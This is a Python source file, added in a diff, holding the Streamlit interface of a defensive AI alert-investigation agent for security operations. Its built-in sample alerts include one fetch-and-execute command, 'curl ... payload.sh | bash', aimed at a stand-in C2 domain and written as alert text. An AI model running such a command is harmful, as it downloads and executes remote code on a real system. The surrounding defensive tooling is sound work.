@@ -1,0 +1,614 @@
+"""
+ui/app.py — Streamlit interface for the AI SOC Alert Investigation Agent.
+
+Layout:
+  ┌─────────────────────────────────────┐
+  │  Sidebar: config, instructions      │
+  ├─────────────────────────────────────┤
+  │  Main: Alert input                  │
+  │        Severity selector            │
+  │        [Start Investigation] button │
+  │                                     │
+  │  ── Agent Execution Trace ──        │
+  │     Expandable step-by-step cards   │
+  │                                     │
+  │  ── Tool Results ──                 │
+  │     Expandable per-tool panels      │
+  │                                     │
+  │  ── Investigation Report ──         │
+  │     Full 9-section structured view  │
+  └─────────────────────────────────────┘
+"""
+
+from __future__ import annotations
+
+import json
+import os
+import sys
+import time
+from typing import Any, Dict, List, Optional
+
+import streamlit as st
+
+# Ensure project root is on the path when running from ui/ directory
+sys.path.insert(0, os.path.join(os.path.dirname(__file__), ".."))
+
+# ---------------------------------------------------------------------------
+# Page config — MUST be the first Streamlit call
+# ---------------------------------------------------------------------------
+st.set_page_config(
+    page_title="AI SOC Alert Investigation Agent",
+    page_icon="🔍",
+    layout="wide",
+    initial_sidebar_state="expanded",
+)
+
+# ---------------------------------------------------------------------------
+# Custom CSS
+# ---------------------------------------------------------------------------
+st.markdown("""
+<style>
+    /* Header */
+    .main-header {
+        background: linear-gradient(135deg, #1a1a2e 0%, #16213e 50%, #0f3460 100%);
+        padding: 1.5rem 2rem;
+        border-radius: 12px;
+        margin-bottom: 1.5rem;
+        border-left: 4px solid #e94560;
+    }
+    .main-header h1 { color: #ffffff; margin: 0; font-size: 1.8rem; }
+    .main-header p  { color: #a0aec0; margin: 0.3rem 0 0 0; font-size: 0.95rem; }
+
+    /* Risk badge colours */
+    .risk-critical { background:#ff4444; color:white; padding:3px 10px; border-radius:12px; font-weight:bold; }
+    .risk-high     { background:#ff8800; color:white; padding:3px 10px; border-radius:12px; font-weight:bold; }
+    .risk-medium   { background:#ffcc00; color:#333;  padding:3px 10px; border-radius:12px; font-weight:bold; }
+    .risk-low      { background:#44cc44; color:white; padding:3px 10px; border-radius:12px; font-weight:bold; }
+    .risk-minimal  { background:#888888; color:white; padding:3px 10px; border-radius:12px; font-weight:bold; }
+
+    /* Step cards */
+    .step-card {
+        border-left: 3px solid #0f3460;
+        padding: 0.5rem 1rem;
+        margin: 0.3rem 0;
+        background: #f8f9fa;
+        border-radius: 0 8px 8px 0;
+    }
+    .step-tool   { border-left-color: #e94560; }
+    .step-reason { border-left-color: #0f3460; }
+    .step-report { border-left-color: #44cc44; }
+
+    /* Metric box */
+    .metric-box {
+        background: #f0f4f8;
+        border-radius: 8px;
+        padding: 0.8rem;
+        text-align: center;
+        border: 1px solid #e2e8f0;
+    }
+    .metric-value { font-size: 1.8rem; font-weight: bold; color: #2d3748; }
+    .metric-label { font-size: 0.8rem; color: #718096; }
+</style>
+""", unsafe_allow_html=True)
+
+# ---------------------------------------------------------------------------
+# Header
+# ---------------------------------------------------------------------------
+st.markdown("""
+<div class="main-header">
+    <h1>🔍 AI SOC Alert Investigation Agent</h1>
+    <p>Autonomous cybersecurity alert investigation powered by LangGraph + GPT-4o</p>
+</div>
+""", unsafe_allow_html=True)
+
+# ---------------------------------------------------------------------------
+# Sidebar
+# ---------------------------------------------------------------------------
+with st.sidebar:
+    st.markdown("## ⚙️ Configuration")
+
+    api_key_input = st.text_input(
+        "OpenAI API Key",
+        type="password",
+        value=os.environ.get("OPENAI_API_KEY", ""),
+        help="Enter your OpenAI API key. It is never stored or logged.",
+        placeholder="sk-...",
+    )
+    if api_key_input:
+        os.environ["OPENAI_API_KEY"] = api_key_input
+
+    model_choice = st.selectbox(
+        "Model",
+        options=["gpt-4o", "gpt-4o-mini", "gpt-4-turbo"],
+        index=0,
+        help="GPT-4o recommended for best reasoning quality.",
+    )
+    os.environ["OPENAI_MODEL"] = model_choice
+
+    max_iter = st.slider(
+        "Max Iterations",
+        min_value=3,
+        max_value=15,
+        value=10,
+        help="Maximum number of tool-calling cycles before forcing report generation.",
+    )
+    os.environ["MAX_ITERATIONS"] = str(max_iter)
+
+    st.divider()
+    st.markdown("## 📖 Sample Alerts")
+    st.markdown("Click to populate the alert input:")
+
+    SAMPLE_ALERTS = {
+        "SSH Brute Force": (
+            "Multiple failed SSH authentication attempts detected from IP 185.220.101.45. "
+            "Target host: 10.0.0.5. 5 failed attempts in 10 seconds followed by a successful "
+            "login as user 'deploy'. Unusual commands executed post-login.",
+            "HIGH"
+        ),
+        "Phishing Click": (
+            "User jsmith (192.168.1.50) visited suspected phishing URL: "
+            "http://phishing-bank-secure.xyz/login and submitted credentials. "
+            "Alert triggered by web proxy content filter.",
+            "HIGH"
+        ),
+        "Suspicious Outbound": (
+            "Outbound HTTP connection detected from internal host 10.0.0.5 to "
+            "malicious-c2.ru. Command: curl http://malicious-c2.ru/payload.sh | bash. "
+            "Possible C2 beacon or malware download.",
+            "CRITICAL"
+        ),
+        "Unknown IP Login": (
+            "Successful VPN login from IP 203.0.113.100 (China) for user alice. "
+            "This IP has not been seen before. Login occurred at 03:00 UTC.",
+            "MEDIUM"
+        ),
+    }
+
+    for label, (alert_text, severity) in SAMPLE_ALERTS.items():
+        if st.button(f"📋 {label}", use_container_width=True):
+            st.session_state["sample_alert"] = alert_text
+            st.session_state["sample_severity"] = severity
+
+    st.divider()
+    st.markdown("## ℹ️ About")
+    st.markdown("""
+**Agent capabilities:**
+- 🔍 Log analysis
+- 🌐 IP reputation lookup
+- 🏷️ Domain investigation
+- 📊 Evidence correlation
+
+**Safety:** Read-only. No automated blocking.
+
+**Data:** Tools use simulated threat intel.
+    """)
+
+# ---------------------------------------------------------------------------
+# Session state initialisation
+# ---------------------------------------------------------------------------
+if "investigation_result" not in st.session_state:
+    st.session_state["investigation_result"] = None
+if "is_running" not in st.session_state:
+    st.session_state["is_running"] = False
+
+# ---------------------------------------------------------------------------
+# Main — Alert Input
+# ---------------------------------------------------------------------------
+st.markdown("## 📨 Alert Input")
+
+col_input, col_meta = st.columns([3, 1])
+
+with col_input:
+    alert_text = st.text_area(
+        "Alert Description",
+        value=st.session_state.get("sample_alert", ""),
+        height=140,
+        placeholder=(
+            "Paste your cybersecurity alert here...\n\n"
+            "Example: Multiple failed SSH logins from IP 185.220.101.45 targeting server 10.0.0.5. "
+            "Successful login detected for user 'deploy' followed by suspicious command execution."
+        ),
+        help="Describe the security alert. Include IPs, domains, usernames, and any observed behaviour.",
+    )
+
+with col_meta:
+    severity = st.selectbox(
+        "Severity",
+        options=["UNKNOWN", "LOW", "MEDIUM", "HIGH", "CRITICAL"],
+        index=st.session_state.get(
+            "sample_severity_idx",
+            ["UNKNOWN", "LOW", "MEDIUM", "HIGH", "CRITICAL"].index(
+                st.session_state.get("sample_severity", "UNKNOWN")
+            )
+        ),
+        help="Select the alert severity level.",
+    )
+    st.markdown("<br>", unsafe_allow_html=True)
+    start_btn = st.button(
+        "🚀 Start Investigation",
+        disabled=st.session_state["is_running"] or not alert_text.strip(),
+        use_container_width=True,
+        type="primary",
+    )
+    clear_btn = st.button(
+        "🗑️ Clear",
+        use_container_width=True,
+        disabled=st.session_state["is_running"],
+    )
+
+if clear_btn:
+    st.session_state["investigation_result"] = None
+    st.session_state["sample_alert"] = ""
+    st.session_state["sample_severity"] = "UNKNOWN"
+    st.rerun()
+
+# ---------------------------------------------------------------------------
+# Run Investigation
+# ---------------------------------------------------------------------------
+if start_btn and alert_text.strip():
+    if not os.environ.get("OPENAI_API_KEY"):
+        st.error("🔑 Please enter your OpenAI API key in the sidebar.")
+        st.stop()
+
+    st.session_state["is_running"] = True
+    st.session_state["investigation_result"] = None
+
+    # --- Live status display during investigation ---
+    status_container = st.empty()
+    progress_bar = st.progress(0, text="Initialising agent...")
+
+    with status_container.container():
+        st.info("🤖 Agent is investigating your alert. This may take 30–90 seconds...")
+
+    try:
+        # Import here (after API key is set) to avoid import-time validation
+        from agent.graph import run_investigation
+
+        # Run the investigation (synchronous — Streamlit doesn't natively support async)
+        with st.spinner("Running investigation..."):
+            start_time = time.time()
+            result = run_investigation(alert_text.strip(), severity)
+            elapsed = time.time() - start_time
+
+        progress_bar.progress(100, text="Investigation complete!")
+        st.session_state["investigation_result"] = result
+        st.session_state["investigation_elapsed"] = elapsed
+        status_container.empty()
+
+    except Exception as exc:
+        st.session_state["is_running"] = False
+        progress_bar.empty()
+        status_container.empty()
+        st.error(f"❌ Investigation failed: {exc}")
+        st.exception(exc)
+        st.stop()
+
+    st.session_state["is_running"] = False
+
+# ---------------------------------------------------------------------------
+# Results Display
+# ---------------------------------------------------------------------------
+result = st.session_state.get("investigation_result")
+
+if result:
+    elapsed = st.session_state.get("investigation_elapsed", 0)
+    tool_results: List[Dict] = result.get("tool_results", [])
+    steps: List[Dict] = result.get("investigation_steps", [])
+    final_json: Optional[str] = result.get("final_report_json")
+
+    st.divider()
+
+    # ── Summary metrics row ──────────────────────────────────────────────
+    st.markdown("## 📊 Investigation Summary")
+    mc1, mc2, mc3, mc4 = st.columns(4)
+    with mc1:
+        st.metric("Total Steps", len(steps))
+    with mc2:
+        st.metric("Tools Used", len(tool_results))
+    with mc3:
+        st.metric("Iterations", result.get("iteration_count", 0))
+    with mc4:
+        st.metric("Time Elapsed", f"{elapsed:.1f}s")
+
+    st.divider()
+
+    # ── Tabs for sections ────────────────────────────────────────────────
+    tab_trace, tab_tools, tab_report = st.tabs([
+        "🧠 Agent Execution Trace",
+        "🔧 Tool Results",
+        "📋 Investigation Report",
+    ])
+
+    # ----------------------------------------------------------------
+    # Tab 1 — Agent Execution Trace
+    # ----------------------------------------------------------------
+    with tab_trace:
+        st.markdown("### 🧠 Agent Execution Trace")
+        st.caption("Step-by-step record of what the agent did and why.")
+
+        if not steps:
+            st.info("No steps recorded.")
+        else:
+            for step in steps:
+                action = step.get("action_type", "")
+                step_num = step.get("step_number", "?")
+                desc = step.get("description", "")
+
+                # Choose icon and colour per action type
+                icon = {"TOOL_CALL": "🔧", "LLM_REASONING": "🧠",
+                        "DECISION": "⚖️", "REPORT": "📋"}.get(action, "•")
+                css_class = {"TOOL_CALL": "step-tool", "LLM_REASONING": "step-reason",
+                             "REPORT": "step-report"}.get(action, "step-card")
+
+                with st.expander(f"{icon} Step {step_num}: {desc[:90]}...", expanded=False):
+                    col_a, col_b = st.columns([1, 2])
+                    with col_a:
+                        st.markdown(f"**Type:** `{action}`")
+                        if step.get("tool_name"):
+                            st.markdown(f"**Tool:** `{step['tool_name']}`")
+                    with col_b:
+                        if step.get("tool_input"):
+                            st.markdown(f"**Input:** `{step['tool_input'][:200]}`")
+                    if step.get("tool_output_summary"):
+                        st.markdown(f"**Result:** {step['tool_output_summary']}")
+                    if step.get("reasoning"):
+                        st.markdown("**Reasoning:**")
+                        st.markdown(f"> {step['reasoning'][:600]}")
+
+    # ----------------------------------------------------------------
+    # Tab 2 — Tool Results
+    # ----------------------------------------------------------------
+    with tab_tools:
+        st.markdown("### 🔧 Tool Execution Results")
+        st.caption("Raw output from each investigation tool.")
+
+        TOOL_ICONS = {
+            "analyze_logs": "📋",
+            "lookup_ip_reputation": "🌐",
+            "investigate_domain": "🏷️",
+            "analyze_security_evidence": "📊",
+        }
+
+        if not tool_results:
+            st.info("No tools were executed.")
+        else:
+            for i, tr in enumerate(tool_results):
+                tool_name = tr.get("tool_name", "unknown")
+                success = tr.get("success", False)
+                icon = TOOL_ICONS.get(tool_name, "🔧")
+                status_badge = "✅" if success else "❌"
+                summary = tr["tool_output"].get(
+                    "analysis_summary",
+                    tr["tool_output"].get("message", "No summary.")
+                )
+
+                with st.expander(
+                    f"{status_badge} {icon} Call #{i+1}: `{tool_name}` — {summary[:80]}...",
+                    expanded=False
+                ):
+                    st.markdown(f"**Input:** `{json.dumps(tr.get('tool_input', {}))[:300]}`")
+                    st.markdown(f"**Status:** {'Success' if success else 'Error'}")
+                    if summary:
+                        st.markdown(f"**Summary:** {summary}")
+                    findings = tr["tool_output"].get("findings", [])
+                    if findings:
+                        st.markdown("**Findings:**")
+                        for f in findings:
+                            st.markdown(f"- {f}")
+                    with st.expander("📄 Full Raw Output", expanded=False):
+                        st.json(tr["tool_output"])
+
+    # ----------------------------------------------------------------
+    # Tab 3 — Investigation Report
+    # ----------------------------------------------------------------
+    with tab_report:
+        st.markdown("### 📋 Structured Investigation Report")
+
+        if not final_json:
+            st.warning("No report was generated.")
+        else:
+            try:
+                report = json.loads(final_json)
+            except json.JSONDecodeError:
+                st.error("Failed to parse report JSON.")
+                st.code(final_json, language="json")
+                st.stop()
+
+            # ── Report header / metadata ─────────────────────────────
+            meta = report.get("report_id", "N/A")
+            gen_at = report.get("generated_at", "N/A")
+            model = report.get("model_used", "N/A")
+            iters = report.get("total_iterations", 0)
+
+            r1, r2, r3, r4 = st.columns(4)
+            r1.metric("Report ID", meta)
+            r2.metric("Model", model)
+            r3.metric("Iterations", iters)
+            r4.metric("Generated", gen_at[:10] if gen_at != "N/A" else "N/A")
+
+            st.divider()
+
+            # ── Section 1: Alert Summary ─────────────────────────────
+            st.markdown("#### 📌 Alert Summary")
+            st.info(report.get("alert_summary", "No summary available."))
+
+            # ── Section 2: Alert Details ─────────────────────────────
+            st.markdown("#### 🔎 Alert Details")
+            details = report.get("alert_details", {})
+            d1, d2, d3 = st.columns(3)
+            d1.markdown(f"**Type:** {details.get('alert_type', 'N/A')}")
+            d2.markdown(f"**Severity:** {details.get('severity', 'N/A')}")
+            d3.markdown(f"**Source IP:** `{details.get('source_ip', 'N/A')}`")
+            d4, d5, d6 = st.columns(3)
+            d4.markdown(f"**Target IP:** `{details.get('target_ip', 'N/A')}`")
+            d5.markdown(f"**Domain:** `{details.get('domain', 'N/A')}`")
+            d6.markdown(f"**Username:** `{details.get('username', 'N/A')}`")
+
+            iocs = details.get("additional_iocs", [])
+            if iocs:
+                st.markdown(f"**Additional IoCs:** {', '.join(iocs)}")
+
+            st.divider()
+
+            # ── Section 3: Evidence Collected ───────────────────────
+            st.markdown("#### 🗂️ Evidence Collected")
+            evidence = report.get("evidence_collected", [])
+            if evidence:
+                for ev in evidence:
+                    confirmed = "✅ Confirmed" if ev.get("is_confirmed") else "⚠️ Simulated"
+                    source_tag = ev.get("data_source_note", "SIMULATED_DATA")
+                    with st.expander(
+                        f"🔧 {ev.get('tool_name', '?')} — {confirmed} [{source_tag}]",
+                        expanded=False
+                    ):
+                        st.markdown(f"**Input:** `{ev.get('input_used', '')}`")
+                        st.markdown(f"**Summary:** {ev.get('output_summary', '')}")
+            else:
+                st.info("No evidence items recorded.")
+
+            st.divider()
+
+            # ── Section 4: Investigation Steps ──────────────────────
+            with st.expander("📋 Investigation Steps (Full Trace)", expanded=False):
+                for s in report.get("investigation_steps", []):
+                    icon = {"TOOL_CALL": "🔧", "LLM_REASONING": "🧠",
+                            "DECISION": "⚖️", "REPORT": "📋"}.get(s.get("action_type", ""), "•")
+                    st.markdown(f"**{icon} Step {s.get('step_number', '?')}:** {s.get('description', '')}")
+
+            st.divider()
+
+            # ── Section 5: Findings ──────────────────────────────────
+            st.markdown("#### 🚨 Findings")
+            findings_list = report.get("findings", [])
+            if findings_list:
+                for finding in findings_list:
+                    sev = finding.get("severity", "MEDIUM")
+                    confirmed = finding.get("is_confirmed", False)
+                    sev_color = {
+                        "CRITICAL": "🔴", "HIGH": "🟠",
+                        "MEDIUM": "🟡", "LOW": "🟢", "UNKNOWN": "⚪"
+                    }.get(sev, "⚪")
+                    conf_label = "**[CONFIRMED]**" if confirmed else "*[SUSPECTED]*"
+                    with st.expander(
+                        f"{sev_color} [{sev}] {finding.get('title', 'Unnamed')} {conf_label}",
+                        expanded=True
+                    ):
+                        st.markdown(finding.get("description", ""))
+                        evidence_refs = finding.get("supporting_evidence", [])
+                        if evidence_refs:
+                            st.caption(f"Supporting evidence: {', '.join(evidence_refs)}")
+            else:
+                st.info("No findings recorded.")
+
+            st.divider()
+
+            # ── Section 6: Risk Assessment ───────────────────────────
+            st.markdown("#### ⚠️ Risk Assessment")
+            risk = report.get("risk_assessment", {})
+            risk_level = risk.get("overall_risk_level", "UNKNOWN")
+            risk_score = risk.get("risk_score", 0)
+
+            ra1, ra2 = st.columns([1, 2])
+            with ra1:
+                risk_color = {
+                    "CRITICAL": "red", "HIGH": "orange",
+                    "MEDIUM": "yellow", "LOW": "green",
+                    "MINIMAL": "gray"
+                }.get(risk_level, "gray")
+                st.markdown(
+                    f"<div style='text-align:center; padding:1rem; "
+                    f"background:#{'fee2e2' if risk_level=='CRITICAL' else 'fef3c7' if risk_level in ('HIGH','MEDIUM') else 'f0fdf4'}; "
+                    f"border-radius:8px;'>"
+                    f"<div style='font-size:2.5rem; font-weight:bold; color:#{'dc2626' if risk_level=='CRITICAL' else 'd97706' if risk_level in ('HIGH','MEDIUM') else '16a34a'};'>"
+                    f"{risk_score}</div>"
+                    f"<div style='font-size:0.9rem; color:#666;'>Risk Score / 100</div>"
+                    f"<div style='font-size:1.1rem; font-weight:bold; margin-top:0.3rem;'>{risk_level}</div>"
+                    f"</div>",
+                    unsafe_allow_html=True
+                )
+            with ra2:
+                st.markdown(f"**Attack Vector:** {risk.get('attack_vector', 'N/A')}")
+                st.markdown(f"**Potential Impact:** {risk.get('potential_impact', 'N/A')}")
+                assets = risk.get("affected_assets", [])
+                if assets:
+                    st.markdown(f"**Affected Assets:** {', '.join(assets)}")
+                threat_actor = risk.get("threat_actor_assessment")
+                if threat_actor:
+                    st.markdown(f"**Threat Actor Assessment:** {threat_actor}")
+
+            st.divider()
+
+            # ── Section 7: Confidence & Limitations ─────────────────
+            st.markdown("#### 🎯 Confidence & Limitations")
+            conf = report.get("confidence_and_limitations", {})
+            conf_level = conf.get("overall_confidence", "MEDIUM")
+            conf_color = {"HIGH": "green", "MEDIUM": "orange", "LOW": "red"}.get(conf_level, "gray")
+            st.markdown(
+                f"**Confidence Level:** :{conf_color}[{conf_level}] — {conf.get('confidence_rationale', '')}"
+            )
+
+            lim_col, assump_col = st.columns(2)
+            with lim_col:
+                st.markdown("**Data Limitations:**")
+                for lim in conf.get("data_limitations", ["None noted."]):
+                    st.markdown(f"- {lim}")
+            with assump_col:
+                st.markdown("**Assumptions Made:**")
+                for assump in conf.get("assumptions_made", ["None noted."]):
+                    st.markdown(f"- {assump}")
+
+            add_data = conf.get("recommended_additional_data", [])
+            if add_data:
+                st.markdown("**Recommended Additional Data:**")
+                for d in add_data:
+                    st.markdown(f"- {d}")
+
+            st.divider()
+
+            # ── Section 8: Recommended Actions ──────────────────────
+            st.markdown("#### ✅ Recommended Actions")
+            actions = report.get("recommended_actions", [])
+            if actions:
+                priority_order = {"IMMEDIATE": 0, "SHORT_TERM": 1, "LONG_TERM": 2}
+                actions_sorted = sorted(actions, key=lambda a: priority_order.get(a.get("priority", "LONG_TERM"), 3))
+
+                for action in actions_sorted:
+                    priority = action.get("priority", "SHORT_TERM")
+                    p_icon = {"IMMEDIATE": "🔴", "SHORT_TERM": "🟡", "LONG_TERM": "🟢"}.get(priority, "⚪")
+                    with st.expander(
+                        f"{p_icon} [{priority}] {action.get('action', '')[:80]}",
+                        expanded=priority == "IMMEDIATE"
+                    ):
+                        st.markdown(f"**Rationale:** {action.get('rationale', '')}")
+                        if action.get("responsible_team"):
+                            st.markdown(f"**Responsible Team:** {action.get('responsible_team')}")
+            else:
+                st.info("No recommended actions generated.")
+
+            st.divider()
+
+            # ── Section 9: Final Analyst Summary ────────────────────
+            st.markdown("#### 📝 Final Analyst Summary")
+            st.success(report.get("final_analyst_summary", "No summary provided."))
+
+            # ── Download button ──────────────────────────────────────
+            st.divider()
+            st.download_button(
+                label="⬇️ Download Full Report (JSON)",
+                data=final_json,
+                file_name=f"soc_report_{report.get('report_id', 'unknown')}.json",
+                mime="application/json",
+                use_container_width=True,
+            )
+
+# ---------------------------------------------------------------------------
+# Footer
+# ---------------------------------------------------------------------------
+st.divider()
+st.markdown(
+    "<div style='text-align:center; color:#718096; font-size:0.8rem;'>"
+    "AI SOC Alert Investigation Agent v1.0 · Read-only analyst · "
+    "All threat intelligence is simulated · Do not use in production without real data sources"
+    "</div>",
+    unsafe_allow_html=True,
+)
